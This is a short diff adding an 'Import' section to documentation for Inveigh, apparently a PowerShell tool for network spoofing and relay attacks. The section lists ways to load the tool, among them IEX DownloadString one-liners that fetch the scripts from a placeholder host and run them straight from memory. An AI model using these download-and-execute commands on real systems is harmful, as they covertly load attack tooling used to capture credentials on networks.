@@ -1,3 +1,16 @@
+# **Import**
+
+* Import with Import-Module  
+`Import-Module ./Inveigh.psd1`  
+
+* Import using the dot source method  
+`. ./Inveigh.ps1`  
+`. ./Inveigh-Relay.ps1`  
+
+* Load into memory using Invoke-Expression    
+`IEX (New-Object Net.WebClient).DownloadString("http://yourhost/Inveigh.ps1")`  
+`IEX (New-Object Net.WebClient).DownloadString("http://yourhost/Inveigh-Relay.ps1")`  
+
 # **Defaults**  
 
 ### Inveigh - elevated privilege mode enabled  
